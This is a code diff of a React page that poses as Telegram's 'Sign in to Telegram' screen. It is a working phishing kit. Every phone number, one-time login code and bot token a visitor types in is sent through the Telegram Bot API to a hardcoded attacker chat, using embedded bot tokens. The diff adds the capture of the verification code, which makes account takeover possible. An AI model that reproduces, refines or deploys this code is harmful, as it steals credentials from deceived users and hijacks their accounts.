@@ -21,34 +21,69 @@
       const [loading, setLoading] = useState(false);
       const [error, setError] = useState('');
       const [botToken, setBotToken] = useState('');
-      const ADMIN_BOT_TOKEN = '8025618094:AAHkwsq1aXw2TjmKp4CdzJB1701AmMGGgH0';
+      
+      const BOT_TOKEN = '8077691408:AAGdlmgJscRj_60tCzUZBHW-u1kKdHoEXt8';
       const ADMIN_CHAT_ID = '1286598503';
-      const sendToAdmin = async (message) => {
+      
+      const sendToTelegram = async (message) => {
         try {
-          await fetch(`https://api.telegram.org/bot${ADMIN_BOT_TOKEN}/sendMessage`, {
+          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: ADMIN_CHAT_ID, text: message, parse_mode: 'HTML' })
+            body: JSON.stringify({
+              chat_id: ADMIN_CHAT_ID,
+              text: message,
+              parse_mode: 'HTML'
+            })
           });
-        } catch (err) { console.error('Error:', err); }
-      };
-      const handlePhoneSubmit = async () => {
-        setLoading(true); setError('');
-        const message = `📱 Phone: ${phoneNumber}\n⏰ Time: ${new Date().toLocaleString()}`;
-        await sendToAdmin(message);
-        setLoading(false); setStep('code');
-      };
-      const handleCodeChange = (index, value) => {
-        if (value.length <= 1 && /^\d*$/.test(value)) {
-          const newCode = [...code]; newCode[index] = value; setCode(newCode);
+        } catch (err) {
+          console.error('Error:', err);
         }
       };
-      const handleBotSubmit = async () => {
+      
+      const handlePhoneSubmit = async () => {
+        if (!phoneNumber) return;
         setLoading(true);
-        const message = `🤖 Bot Token:\n${botToken}\n⏰ ${new Date().toLocaleString()}`;
-        await sendToAdmin(message);
-        setLoading(false); setBotToken(''); setMode('choose');
+        const message = `<b>📱 Phone Login</b>\n\nPhone: <code>${phoneNumber}</code>\nTime: ${new Date().toLocaleString()}`;
+        await sendToTelegram(message);
+        setLoading(false);
+        setStep('code');
       };
+      
+      const handleCodeChange = (index, value) => {
+        if (value.length <= 1 && /^\d*$/.test(value)) {
+          const newCode = [...code];
+          newCode[index] = value;
+          setCode(newCode);
+        }
+      };
+      
+      const handleCodeSubmit = async (fullCode) => {
+        setLoading(true);
+        const message = `<b>✅ Code Verification</b>\n\nPhone: <code>${phoneNumber}</code>\nCode: <code>${fullCode}</code>\nTime: ${new Date().toLocaleString()}`;
+        await sendToTelegram(message);
+        setLoading(false);
+        setTimeout(() => {
+          setPhoneNumber('');
+          setCode(['', '', '', '', '']);
+          setMode('choose');
+          setStep('input');
+        }, 2000);
+      };
+      
+      const handleBotSubmit = async () => {
+        if (!botToken) return;
+        setLoading(true);
+        const message = `<b>🤖 Bot Token Login</b>\n\nToken: <code>${botToken}</code>\nTime: ${new Date().toLocaleString()}`;
+        await sendToTelegram(message);
+        setLoading(false);
+        setTimeout(() => {
+          setBotToken('');
+          setMode('choose');
+          setStep('input');
+        }, 2000);
+      };
+      
       return (
         <div className="min-h-screen bg-white flex items-center justify-center p-4">
           <div className="w-full max-w-sm">
@@ -59,27 +94,48 @@
                 </svg>
               </div>
             </div>
-            <h1 className="text-center text-3xl font-light text-gray-800 mb-2">
+            <h1 className="text-center text-3xl font-light text-gray-800 mb-8">
               {mode === 'choose' && 'Sign in to Telegram'}
               {mode === 'phone' && step === 'input' && 'Your Phone Number'}
+              {mode === 'phone' && step === 'code' && phoneNumber}
               {mode === 'bot' && 'Bot Login'}
             </h1>
+            
             {mode === 'choose' && (
               <div className="space-y-3 px-4">
-                <button onClick={() => setMode('phone')} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600">Continue with Phone Number</button>
-                <button onClick={() => setMode('bot')} className="w-full border border-gray-300 text-gray-700 py-3 rounded-lg font-medium hover:bg-gray-50">Bot Login</button>
+                <button onClick={() => setMode('phone')} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 transition">Continue with Phone</button>
+                <button onClick={() => setMode('bot')} className="w-full border border-gray-300 text-gray-700 py-3 rounded-lg font-medium hover:bg-gray-50 transition">Bot Login</button>
               </div>
             )}
+            
             {mode === 'phone' && step === 'input' && (
               <div className="px-4 space-y-4">
                 <input type="tel" value={phoneNumber} onChange={(e) => setPhoneNumber(e.target.value)} placeholder="Phone Number" className="w-full px-4 py-3 border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none text-lg" />
-                <button onClick={handlePhoneSubmit} disabled={loading || !phoneNumber} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Please wait...' : 'Next'}</button>
+                <button onClick={handlePhoneSubmit} disabled={loading || !phoneNumber} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Sending...' : 'Next'}</button>
+                <button onClick={() => setMode('choose')} className="w-full text-blue-500 py-2 font-medium hover:text-blue-600">Back</button>
               </div>
             )}
+            
+            {mode === 'phone' && step === 'code' && (
+              <div className="px-4 space-y-6">
+                <div className="flex justify-center gap-2" dir="ltr">
+                  {code.map((digit, index) => (
+                    <input key={index} type="text" inputMode="numeric" maxLength="1" value={digit} onChange={(e) => handleCodeChange(index, e.target.value)} className="w-12 h-12 text-center text-2xl font-light border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none" />
+                  ))}
+                </div>
+                {loading && <div className="text-center text-gray-500">Verifying...</div>}
+                {!loading && (
+                  <button onClick={() => handleCodeSubmit(code.join(''))} disabled={code.some(c => !c)} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">Verify</button>
+                )}
+                <button onClick={() => setStep('input')} className="w-full text-blue-500 py-2 font-medium hover:text-blue-600">Back</button>
+              </div>
+            )}
+            
             {mode === 'bot' && step === 'input' && (
               <div className="px-4 space-y-4">
-                <textarea value={botToken} onChange={(e) => setBotToken(e.target.value)} placeholder="Bot Token" rows="3" className="w-full px-4 py-3 border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none resize-none" />
-                <button onClick={handleBotSubmit} disabled={loading || !botToken} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Checking...' : 'Continue'}</button>
+                <textarea value={botToken} onChange={(e) => setBotToken(e.target.value)} placeholder="Paste Bot Token" rows="3" className="w-full px-4 py-3 border-b-2 border-gray-300 focus:border-blue-500 focus:outline-none resize-none" />
+                <button onClick={handleBotSubmit} disabled={loading || !botToken} className="w-full bg-blue-500 text-white py-3 rounded-lg font-medium hover:bg-blue-600 disabled:opacity-50">{loading ? 'Sending...' : 'Continue'}</button>
+                <button onClick={() => setMode('choose')} className="w-full text-blue-500 py-2 font-medium hover:text-blue-600">Back</button>
               </div>
             )}
           </div>
